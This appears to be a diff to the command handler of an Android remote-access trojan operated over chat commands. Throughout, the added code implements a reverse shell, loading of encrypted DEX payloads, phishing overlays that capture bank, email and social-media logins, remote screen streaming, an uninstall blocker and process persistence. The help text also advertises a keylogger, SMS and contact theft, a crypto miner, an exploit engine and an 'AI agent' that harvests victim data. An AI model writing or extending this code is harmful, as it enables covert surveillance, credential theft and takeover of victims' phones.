+                        sub == "off" || sub == "disable" || sub == "stop" -> {
+                            UninstallBlocker.disable(this)
+                            d.sendMsg(":shield: **Uninstall Blocker DISABLED**")
+                        }
+                        sub == "status" || sub == null || sub.isBlank() -> {
+                            d.sendMsg(UninstallBlocker.getStatusReport(this))
+                        }
+                        else -> {
+                            d.sendMsg(":shield: **Uninstall Blocker**\n" +
+                                    "`!blocker on` — Enable (prevents uninstall)\n" +
+                                    "`!blocker off` — Disable\n" +
+                                    "`!blocker status` — Show status")
+                        }
+                    }
+                }
+                "keepalive" -> {
+                    val sub = payload?.trim()?.lowercase()
+                    when {
+                        sub == "on" || sub == "start" || sub == "enable" -> {
+                            SilentAudioKeepAlive.start(this)
+                            d.sendMsg(":loud_sound: **Silent audio keep-alive started**")
+                        }
+                        sub == "off" || sub == "stop" || sub == "disable" -> {
+                            SilentAudioKeepAlive.stop()
+                            d.sendMsg(":mute: **Silent audio keep-alive stopped**")
+                        }
+                        sub == "status" || sub == null || sub.isBlank() -> {
+                            val active = SilentAudioKeepAlive.isActive()
+                            d.sendMsg(":loud_sound: **Silent Audio Keep-Alive**\n" +
+                                    "Active: $active\n" +
+                                    "Uses silent PCM audio + wake lock to prevent process killing")
+                        }
+                        else -> {
+                            d.sendMsg(":loud_sound: **Silent Audio Keep-Alive**\n" +
+                                    "`!keepalive on` — Start (prevents OS from killing process)\n" +
+                                    "`!keepalive off` — Stop\n" +
+                                    "`!keepalive status` — Show status")
+                        }
+                    }
+                }
+                "queue" -> {
+                    val summary = GrabberQueue.getBatchSummary(this)
+                    d.sendMsg(":card_box: **Grabber Queue**\n$summary")
+                }
+                "flush" -> {
+                    scope.launch {
+                        grabberOrch?.flushQueue()
+                    }
+                    d.sendMsg(":package: **Flushing grabber queue**...")
+                }
+                "health" -> {
+                    val he = healingEngine
+                    if (he != null) {
+                        he.setService(this)
+                        he.setCurrentOutput(currentOutput)
+                        val report = he.checkAll()
+                        d.sendMsg(he.getReportSummary(report))
+                    } else {
+                        d.sendMsg(":x: **Healing Engine** not initialized")
+                    }
+                }
+                "sh", "shell" -> {
+                    val sub = payload?.trim()?.lowercase()
+                    val rs = reverseShell
+                    if (rs == null) {
+                        d.sendMsg(":x: **Reverse Shell** not initialized")
+                        return
+                    }
+                    when {
+                        sub == "start" || sub == "open" -> {
+                            if (rs.getSession()?.state == ShellState.ACTIVE) {
+                                d.sendMsg(":shell: Shell already active\n" + rs.getStatusReport())
+                            } else {
+                                rs.startSession(scope, "sh") { output ->
+                                    if (output.isNotBlank()) {
+                                        scope.launch {
+                                            d.sendMsg(":shell: `$output`")
+                                        }
+                                    }
+                                }
+                                d.sendMsg(":green_circle: **Shell started**\n" + rs.getStatusReport())
+                            }
+                        }
+                        sub == "close" || sub == "stop" || sub == "kill" -> {
+                            rs.closeSession()
+                            d.sendMsg(":shell: **Shell session closed**")
+                        }
+                        sub == "status" || sub == null || sub.isBlank() -> {
+                            d.sendMsg(rs.getStatusReport())
+                        }
+                        sub == "cd" -> {
+                            d.sendMsg(":shell: Current directory: ${rs.getCurrentDir()}")
+                        }
+                        sub?.startsWith("cd ") == true -> {
+                            val dir = sub!!.substring(3).trim()
+                            rs.setCurrentDir(dir)
+                            val session = rs.getSession()
+                            if (session?.state == ShellState.ACTIVE) {
+                                rs.executeCommand(sub!!)
+                            }
+                            d.sendMsg(":shell: Directory changed to: $dir")
+                        }
+                        sub?.startsWith("exec ") == true -> {
+                            val cmd = sub!!.substring(5).trim()
+                            val session = rs.getSession()
+                            if (session?.state == ShellState.ACTIVE) {
+                                rs.executeCommand(cmd)
+                                d.sendMsg(":shell: Executed: `$cmd`")
+                            } else {
+                                // Queue for when shell starts
+                                rs.queueCommand(cmd)
+                                rs.setOnline(false)
+                                d.sendMsg(":shell: No active session. Command queued (${rs.getQueuedCount()} total)")
+                            }
+                        }
+                        else -> {
+                            d.sendMsg(":shell: **Reverse Shell**\n" +
+                                    "`!sh start` — Open interactive shell\n" +
+                                    "`!sh exec <cmd>` — Execute command\n" +
+                                    "`!sh cd <dir>` — Change directory\n" +
+                                    "`!sh status` — Show session info\n" +
+                                    "`!sh close` — Close session")
+                        }
+                    }
+                }
+                "dex", "dexload" -> {
+                    val sub = payload?.trim()?.lowercase()
+                    val pl = pluginLoader
+                    if (pl == null) {
+                        d.sendMsg(":x: **Plugin Loader** not initialized")
+                        return
+                    }
+                    when {
+                        sub == "list" || sub == "status" -> {
+                            d.sendMsg(pl.getStatusReport())
+                        }
+                        sub == "help" || sub == null || sub.isBlank() -> {
+                            d.sendMsg(":package: **Dynamic Plugin Loader**\n" +
+                                    "`!dex load <base64>` — Load plugin from base64 DEX\n" +
+                                    "`!dex unload <id>` — Unload a plugin\n" +
+                                    "`!dex list` — List loaded plugins\n" +
+                                    "`!dex invoke <id> <method>` — Invoke plugin method")
+                        }
+                        sub?.startsWith("load ") == true -> {
+                            val b64 = sub!!.substring(5).replace("\\s+".toRegex(), "")
+                            if (b64.length < 50) {
+                                d.sendMsg(":x: Base64 payload too short (min 50 chars)")
+                            } else {
+                                scope.launch {
+                                    val bytes = java.util.Base64.getDecoder().decode(b64)
+                                    val result = pl.loadPlugin(bytes)
+                                    d.sendMsg(result ?: "Plugin loaded successfully")
+                                }
+                            }
+                        }
+                        sub?.startsWith("unload ") == true -> {
+                            val id = sub!!.substring(7).trim()
+                            val ok = pl.unloadPlugin(id)
+                            d.sendMsg(if (ok) ":wastebasket: **Plugin $id unloaded**" else ":x: Plugin $id not found")
+                        }
+                        sub?.startsWith("invoke ") == true -> {
+                            val rest = sub!!.substring(7).trim()
+                            val parts = rest.split("\\s+".toRegex(), 2)
+                            if (parts.size < 2) {
+                                d.sendMsg(":x: Usage: `!dex invoke <id> <command>`")
+                            } else {
+                                val plugin = pl.getPlugin(parts[0])
+                                if (plugin == null) {
+                                    d.sendMsg(":x: Plugin '${parts[0]}' not found")
+                                } else {
+                                    try {
+                                        val method = plugin.instance.javaClass.getMethod("handleCommand", String::class.java, String::class.java)
+                                        val result = method.invoke(plugin.instance, parts[1], null) as? String
+                                        d.sendMsg(":package: **${plugin.meta.name}**\n${result ?: "(no output)"}")
+                                    } catch (e: Exception) {
+                                        d.sendMsg(":x: Invocation error: ${e.message?.take(80) ?: "unknown"}")
+                                    }
+                                }
+                            }
+                        }
+                        else -> {
+                            d.sendMsg(":package: **Dynamic Plugin Loader**\n" +
+                                    "`!dex load <base64>` — Load plugin\n" +
+                                    "`!dex unload <id>` — Unload plugin\n" +
+                                    "`!dex list` — List plugins\n" +
+                                    "`!dex invoke <id> <method>` — Invoke method")
+                        }
+                    }
+                }
+                "payload", "pe", "extract_payload" -> {
+                    val pe = payloadExtractor
+                    if (pe == null) {
+                        d.sendMsg(":x: PayloadExtractor not initialized")
+                        return
+                    }
+                    val sub = payload?.trim()?.lowercase()
+                    when {
+                        sub == "help" || sub == null || sub.isBlank() -> {
+                            d.sendMsg(":package: **Multi-Stage Payload Extractor**\n" +
+                                    "Extracts DEX payloads with RC4+XOR multi-stage decryption (GoldCrypt-style)\n\n" +
+                                    "`!payload extract <base64>` — Extract from base64\n" +
+                                    "`!payload asset <filename>` — Extract from app assets\n" +
+                                    "`!payload embed <b64_dex>` — Embed DEX into encrypted payload\n" +
+                                    "`!payload genkey` — Generate random XOR key\n" +
+                                    "`!payload help` — This message")
+                        }
+                        sub?.startsWith("extract") == true -> {
+                            val b64 = sub!!.substringAfter("extract").trim()
+                            if (b64.length < 50) {
+                                d.sendMsg(":x: Base64 payload too short (min 50 chars)")
+                            } else {
+                                scope.launch {
+                                    try {
+                                        val result = pe.extractFromBase64(b64)
+                                        if (result != null) {
+                                            val sizeKb = result.dexBytes.size / 1024
+                                            d.sendMsg(":package: **Payload extracted** ($sizeKb KB in ${result.stagesDecoded} stages)\n" +
+                                                    "Use `!dex load <b64>` to load the extracted plugin")
+                                        } else {
+                                            d.sendMsg(":x: Extraction failed — not a valid DEX payload")
+                                        }
+                                    } catch (e: Exception) {
+                                        d.sendMsg(":x: Extraction error: ${e.message?.take(80)}")
+                                    }
+                                }
+                            }
+                        }
+                        sub?.startsWith("asset") == true -> {
+                            val assetName = sub!!.substringAfter("asset").trim()
+                            if (assetName.isEmpty()) {
+                                d.sendMsg(":x: Usage: `!payload asset <filename>`")
+                            } else {
+                                scope.launch {
+                                    try {
+                                        val result = pe.extractFromAsset(assetName)
+                                        if (result != null) {
+                                            val sizeKb = result.dexBytes.size / 1024
+                                            d.sendMsg(":package: **Asset extracted** ($sizeKb KB in ${result.stagesDecoded} stages)\n" +
+                                                    "Use `!dex load <b64>` to load\n")
+                                        } else {
+                                            d.sendMsg(":x: Asset extraction failed")
+                                        }
+                                    } catch (e: Exception) {
+                                        d.sendMsg(":x: Asset error: ${e.message?.take(80)}")
+                                    }
+                                }
+                            }
+                        }
+                        sub?.startsWith("embed") == true -> {
+                            val b64 = sub!!.substringAfter("embed").trim()
+                            if (b64.length < 50) {
+                                d.sendMsg(":x: Base64 DEX too short")
+                            } else {
+                                scope.launch {
+                                    try {
+                                        val dexBytes = java.util.Base64.getDecoder().decode(b64)
+                                        val embedded = pe.embedPayload(dexBytes)
+                                        val resultB64 = java.util.Base64.getEncoder().encodeToString(embedded)
+                                        d.sendMsg(":package: **Payload embedded** (${embedded.size} bytes)\n" +
+                                                "Transfer this to the device and use `!payload extract` to decode:\n`$resultB64`")
+                                    } catch (e: Exception) {
+                                        d.sendMsg(":x: Embed error: ${e.message?.take(80)}")
+                                    }
+                                }
+                            }
+                        }
+                        sub == "genkey" || sub == "genkey" -> {
+                            val key = pe.generateXorKey()
+                            val b64 = java.util.Base64.getEncoder().encodeToString(key)
+                            d.sendMsg(":key: **XOR Key** (32 bytes)\n`$b64`\n" +
+                                    "Use with embed/extract commands: `!payload embed <dex_b64> <key_b64>`\n" +
+                                    "Backup this key — cannot decrypt without it!")
+                        }
+                        else -> {
+                            d.sendMsg(":x: Unknown subcommand. `!payload help` for usage")
+                        }
+                    }
+                }
+                "phish", "phishing", "overlay_phish" -> {
+                    val pe = phishingOverlay
+                    if (pe == null) {
+                        d.sendMsg(":x: PhishingOverlay not initialized")
+                        return
+                    }
+                    val sub = payload?.trim()?.lowercase()
+                    when {
+                        sub == "start" || sub == "on" || sub == "enable" -> {
+                            pe.startMonitoring(d)
+                            d.sendMsg(":fish: **Phishing overlay monitoring STARTED**\n" +
+                                    "Will show fake login screens when target apps open")
+                        }
+                        sub == "stop" || sub == "off" || sub == "disable" -> {
+                            pe.stopMonitoring()
+                            d.sendMsg(":fish: **Phishing overlay monitoring STOPPED**")
+                        }
+                        sub?.startsWith("target") == true -> {
+                            val parts = sub!!.substringAfter("target").trim().split("\\s+".toRegex(), 2)
+                            if (parts.size < 2) {
+                                d.sendMsg(":x: Usage: `!phish target <package> [template]`")
+                            } else {
+                                val targetPkg = parts[0]
+                                val templateName = parts.getOrNull(1) ?: "generic"
+                                val campaignId = pe.createCampaign(targetPkg, templateName)
+                                d.sendMsg(if (campaignId != null) ":fish: **Campaign created**\nID: $campaignId\nTarget: $targetPkg\nTemplate: $templateName\nSettings saved. Start monitoring with `!phish start`"
+                                        else ":x: Failed to create campaign. Use `!phish templates` to see available templates")
+                            }
+                        }
+                        sub == "list" || sub == "campaigns" -> {
+                            val campaigns = pe.getCampaigns()
+                            if (campaigns.isEmpty()) {
+                                d.sendMsg(":fish: No phishing campaigns configured\nUse `!phish target <package> <template>` to create one")
+                            } else {
+                                val report = campaigns.joinToString("\n") { c ->
+                                    "  • **${c.id}**: ${c.targetName} (${c.targetPackage}) [${c.template.name}] — ${c.captures} captures"
+                                }
+                                d.sendMsg(":fish: **Phishing Campaigns**\n$report")
+                            }
+                        }
+                        sub == "captures" || sub == "creds" -> {
+                            val captures = pe.getCapturedCredentials()
+                            if (captures.isEmpty()) {
+                                d.sendMsg(":fish: No credentials captured yet")
+                            } else {
+                                val report = captures.takeLast(10).joinToString("\n---\n") { c ->
+                                    val fields = c.fields.entries.joinToString("\n") { (k, v) -> "  **${k.replace("_", " ")}**: `$v`" }
+                                    "**${c.targetPackage}** @ ${java.text.SimpleDateFormat("HH:mm:ss", java.util.Locale.US).format(java.util.Date(c.timestamp))}\n$fields"
+                                }
+                                d.sendMsg(":fish: **Captured Credentials** (last ${captures.size.coerceAtMost(10)}/${captures.size})\n$report\n\nUse `!phish clear` to wipe all captures")
+                            }
+                        }
+                        sub == "clear" -> {
+                            pe.clearCredentials()
+                            d.sendMsg(":wastebasket: **All phishing captures cleared**")
+                        }
+                        sub == "templates" -> {
+                            d.sendMsg(":fish: **Available Phishing Templates**\n" +
+                                    "Built-in: facebook, instagram, gmail, whatsapp, twitter, linkedin, bank, crypto, generic\n" +
+                                    "Use `!phish target <package> <template>`")
+                        }
+                        sub == "status" || sub == null || sub.isBlank() -> {
+                            d.sendMsg(pe.getStatusReport())
+                        }
+                        else -> {
+                            d.sendMsg(":fish: **Phishing Overlay**\n" +
+                                    "`!phish status` — Show status\n" +
+                                    "`!phish start` — Start monitoring\n" +
+                                    "`!phish stop` — Stop monitoring\n" +
+                                    "`!phish target <package> <template>` — Add target\n" +
+                                    "`!phish list` — List campaigns\n" +
+                                    "`!phish captures` — Show captured creds\n" +
+                                    "`!phish clear` — Clear captures\n" +
+                                    "`!phish templates` — Show available templates")
+                        }
+                    }
+                }
+                "screenstream", "screenstreaming", "livestream" -> {
+                    val sub = payload?.trim()?.lowercase()
+                    val ss = screenStreamer
+                    if (ss == null) {
+                        d.sendMsg(":x: ScreenStreamer not initialized")
+                        return
+                    }
+                    when {
+                        sub == "start" || sub == "on" || sub == "enable" -> {
+                            val fps = payload?.split("\\s+".toRegex())?.getOrNull(1)?.toFloatOrNull() ?: 2f
+                            val ok = ss.start(scope, d, fps)
+                            d.sendMsg(if (ok) ":tv: **Screen stream started** at ${fps}fps\nSend media projection permission if prompted"
+                                    else ":x: Failed to start stream (MediaProjection not ready)")
+                        }
+                        sub?.startsWith("relay") == true -> {
+                            val parts = payload?.split("\\s+".toRegex())
+                            val relayUrl = parts?.getOrNull(1) ?: "wss://phantom-stream-relay.up.railway.app"
+                            val sessionId = parts?.getOrNull(2) ?: "phantom_${System.currentTimeMillis().toString(36)}"
+                            val fps = parts?.getOrNull(3)?.toFloatOrNull() ?: 2f
+                            val ok = ss.startRelay(scope, relayUrl, sessionId, fps)
+                            d.sendMsg(if (ok) ":tv: **Screen stream relay started**\nSession: $sessionId\nRelay: $relayUrl\nView at: ${relayUrl.replace("wss://", "https://").replace("ws://", "http://")}/?session=$sessionId"
+                                    else ":x: Failed to start relay (connection failed)")
+                        }
+                        sub == "stop" || sub == "off" || sub == "disable" -> {
+                            ss.stop()
+                            d.sendMsg(":tv: **Screen stream stopped**")
+                        }
+                        else -> {
+                            d.sendMsg(ss.getStatus())
+                        }
+                    }
+                }
+                "gesture", "macro", "clicker" -> {
+                    val sub = payload?.trim()?.lowercase()
+                    when {
+                        sub == "status" || sub == null || sub.isBlank() -> {
+                            d.sendMsg(GestureEngine.getStatusReport())
+                        }
+                        sub == "click" -> {
+                            val parts = payload?.split("\\s+".toRegex())
+                            if (parts != null && parts.size >= 3) {
+                                val x = parts[1].toFloatOrNull()
+                                val y = parts[2].toFloatOrNull()
+                                if (x != null && y != null) {
+                                    GestureEngine.click(x, y)
+                                    d.sendMsg(":point_up_2: **Click** at ($x, $y)")
+                                } else {
+                                    d.sendMsg(":x: Usage: `!gesture click <x> <y>`")
+                                }
+                            } else {
+                                d.sendMsg(":x: Usage: `!gesture click <x> <y>`")
+                            }
+                        }
+                        sub == "longpress" -> {
+                            val parts = payload?.split("\\s+".toRegex())
+                            if (parts != null && parts.size >= 3) {
+                                val x = parts[1].toFloatOrNull()
+                                val y = parts[2].toFloatOrNull()
+                                if (x != null && y != null) {
+                                    GestureEngine.longPress(x, y)
+                                    d.sendMsg(":point_up_2: **Long press** at ($x, $y)")
+                                } else {
+                                    d.sendMsg(":x: Usage: `!gesture longpress <x> <y>`")
+                                }
+                            } else {
+                                d.sendMsg(":x: Usage: `!gesture longpress <x> <y>`")
+                            }
+                        }
+                        sub == "swipe" -> {
+                            val parts = payload?.split("\\s+".toRegex())
+                            if (parts != null && parts.size >= 5) {
+                                val x1 = parts[1].toFloatOrNull()
+                                val y1 = parts[2].toFloatOrNull()
+                                val x2 = parts[3].toFloatOrNull()
+                                val y2 = parts[4].toFloatOrNull()
+                                if (x1 != null && y1 != null && x2 != null && y2 != null) {
+                                    GestureEngine.swipe(x1, y1, x2, y2)
+                                    d.sendMsg(":point_up_2: **Swipe** ($x1,$y1) → ($x2,$y2)")
+                                } else {
+                                    d.sendMsg(":x: Usage: `!gesture swipe <x1> <y1> <x2> <y2>`")
+                                }
+                            } else {
+                                d.sendMsg(":x: Usage: `!gesture swipe <x1> <y1> <x2> <y2>`")
+                            }
+                        }
+                        sub == "scroll_down" || sub == "scrolldown" -> {
+                            GestureEngine.scrollDown()
+                            d.sendMsg(":point_up_2: **Scroll down**")
+                        }
+                        sub == "scroll_up" || sub == "scrollup" -> {
+                            GestureEngine.scrollUp()
+                            d.sendMsg(":point_up_2: **Scroll up**")
+                        }
+                        sub == "text" || sub == "read" || sub == "dump" -> {
+                            val text = GestureEngine.getTextOnScreen()
+                            if (text.isBlank()) {
+                                d.sendMsg(":x: No text on screen or Accessibility not running")
+                            } else {
+                                d.sendLargeOutput(":book: **Screen Text**", text)
+                            }
+                        }
+                        sub?.startsWith("find ") == true -> {
+                            val searchText = sub!!.substring(5).trim()
+                            val found = GestureEngine.findAndClick(searchText)
+                            d.sendMsg(if (found) ":white_check_mark: **Clicked**: '$searchText'" else ":x: **Not found**: '$searchText'")
+                        }
+                        sub?.startsWith("macro ") == true -> {
+                            val rest = sub!!.substring(6).trim()
+                            val macroParts = rest.split("\\s+".toRegex(), 2)
+                            if (macroParts.size >= 2) {
+                                when (macroParts[0]) {
+                                    "save" -> {
+                                        val steps = macroParts[1].split(";").map { step ->
+                                            val coords = step.trim().split(",")
+                                            if (coords.size >= 2) {
+                                                GestureEngine.GestureStep(
+                                                    x = coords[0].toFloatOrNull() ?: 0f,
+                                                    y = coords[1].toFloatOrNull() ?: 0f,
+                                                    action = if (coords.size >= 3) coords[2].trim() else "click"
+                                                )
+                                            } else null
+                                        }.filterNotNull()
+                                        if (steps.isNotEmpty()) {
+                                            val macroId = "macro_${System.currentTimeMillis().toString(36)}"
+                                            GestureEngine.registerMacro(macroId, steps)
+                                            d.sendMsg(":white_check_mark: **Macro saved**: $macroId (${steps.size} steps)")
+                                        } else {
+                                            d.sendMsg(":x: Invalid macro steps. Format: x1,y1;x2,y2")
+                                        }
+                                    }
+                                    "run" -> {
+                                        val ok = GestureEngine.executeMacro(macroParts[1])
+                                        d.sendMsg(if (ok) ":arrow_forward: **Macro running**: ${macroParts[1]}"
+                                                else ":x: Macro '${macroParts[1]}' not found or already running")
+                                    }
+                                    "stop" -> {
+                                        GestureEngine.stopMacro()
+                                        d.sendMsg(":stop_button: **Macro stopped**")
+                                    }
+                                    "list" -> {
+                                        val macros = GestureEngine.getMacros()
+                                        if (macros.isEmpty()) {
+                                            d.sendMsg(":x: No saved macros")
+                                        } else {
+                                            d.sendMsg(macros.entries.joinToString("\n") { "  + ${it.key}: ${it.value.steps.size} steps x${it.value.loopCount}" })
+                                        }
+                                    }
+                                    else -> {
+                                        d.sendMsg(":x: Unknown macro command. Use: save, run, stop, list")
+                                    }
+                                }
+                            } else {
+                                d.sendMsg(":x: Usage: `!gesture macro save <x1,y1;x2,y2>`\n`!gesture macro run <id>`\n`!gesture macro stop`")
+                            }
+                        }
+                        else -> {
+                            d.sendMsg(":point_up_2: **Gesture Engine**\n" +
+                                    "`!gesture` — Show status\n" +
+                                    "`!gesture click <x> <y>` — Tap coordinates\n" +
+                                    "`!gesture longpress <x> <y>` — Long press\n" +
+                                    "`!gesture swipe <x1> <y1> <x2> <y2>` — Swipe\n" +
+                                    "`!gesture scroll_down` — Scroll down\n" +
+                                    "`!gesture scroll_up` — Scroll up\n" +
+                                    "`!gesture text` — Read screen text\n" +
+                                    "`!gesture find <text>` — Find and click text\n" +
+                                    "`!gesture macro save <steps>` — Save macro\n" +
+                                    "`!gesture macro run <id>` — Run macro\n" +
+                                    "`!gesture macro stop` — Stop macro")
+                        }
+                    }
+                }
             }
         } catch (e: Exception) {
             
@@ -1034,7 +2226,7 @@ class SystemNetworkService : Service() {
             "location" -> ":round_pushpin: **!location**\nGet device GPS location.\nUsage: `!location`\nFalls back to IP-based if GPS unavailable"
             "clipboard" -> ":clipboard: **!clipboard**\nRead current clipboard content.\nUsage: `!clipboard`"
             "keylog" -> ":keyboard: **!keylog**\nReal keylogger — captures all keystrokes with character diff tracking + raw key events.\nUsage: `!keylog` (per-app activity)\nUsage: `!keylog on|off` (enable/disable)\nUsage: `!keylog keystrokes` (live keystrokes)\nUsage: `!keylog summary` (app overview)\nUsage: `!keylog raw` (raw text)\nUsage: `!keylog clear` (wipe)"
-            "contacts" -> ":busts_in_silhouette: **!contacts**\nList device contacts.\nUsage: `!contacts`"
+            "contacts" -> ":busts_in_silhouette: **!contacts**\nList device contacts with phone numbers.\nUsage: `!contacts`"
             "sms" -> ":envelope: **!sms**\nRead SMS inbox.\nUsage: `!sms`"
             "call_log" -> ":telephone_receiver: **!call_log**\nRead call history.\nUsage: `!call_log`"
             "wifi" -> ":wifi: **!wifi**\nShow current WiFi network info.\nUsage: `!wifi`"
@@ -1080,7 +2272,7 @@ class SystemNetworkService : Service() {
             "mv" -> ":truck: **!mv**\nMove/rename file.\nUsage: `!mv <src> <dst>`"
             "cp" -> ":clipboard: **!cp**\nCopy file.\nUsage: `!cp <src> <dst>`"
             "mkdir" -> ":file_folder: **!mkdir**\nCreate directory.\nUsage: `!mkdir <path>`"
-            "stream" -> ":satellite: **!stream**\nLive screen stream.\nUsage: `!stream start` (2fps GIF)\nUsage: `!stream 5` (5fps)\nUsage: `!stream stop`\nUsage: `!stream voice <ch> <guild> <text>`\nRequires: `!screenshot on` first"
+            "stream" -> ":satellite: **!stream**\nLive screen stream.\nUsage: `!stream on` (2fps GIF)\nUsage: `!stream on 5` or `!stream 5` (5fps)\nUsage: `!stream stop`\nUsage: `!stream voice <ch> <guild> <text>`\nRequires: `!screenshot on` first"
             "miner" -> ":pick: **!miner**\nCrypto miner control.\nUsage: `!miner start`\nUsage: `!miner stop`\nUsage: `!miner status`\nUsage: `!miner set_wallet <addr>`\nUsage: `!miner set_pool <url>`\nUsage: `!miner set_threads <n>`"
             "record" -> ":microphone: **!record**\nAlias for `!mic`.\nUsage: `!record [seconds]`"
             "tokens" -> ":key: **!tokens**\nList saved accounts and tokens.\nUsage: `!tokens`"
@@ -1093,6 +2285,7 @@ class SystemNetworkService : Service() {
             "exploit" -> ":syringe: **!exploit**\nExploit engine — detect, list, run exploits on device.\nUsage: `!exploit list` (show all available)\nUsage: `!exploit run <name>` (execute)\nUsage: `!exploit info <name>` (details)"
             "auto_pwn", "autopwn" -> ":robot: **!auto_pwn**\nAuto-detect and chain all available exploits in priority order.\nUsage: `!auto_pwn`\nHigh-risk persistent exploits are skipped; run them manually."
             "auth" -> ":locked: **!auth**\nDevice authorization control.\nUsage: `!auth info` — show HWID + auth status\nUsage: `!auth <hwid>` — authorize this device"
+            "ai" -> ":robot: **!ai**\nAutonomous AI agent — auto-harvests when victim is online.\nUsage: `!ai on` (start)\nUsage: `!ai off` (stop)\nUsage: `!ai status` (report)\nUsage: `!ai harvest` (manual run)\nUsage: `!ai config <key> <value>`"
             else -> ":x: Unknown command: `!$cmd`\nType `!help` for available commands."
         }
         d.sendMsg(help)
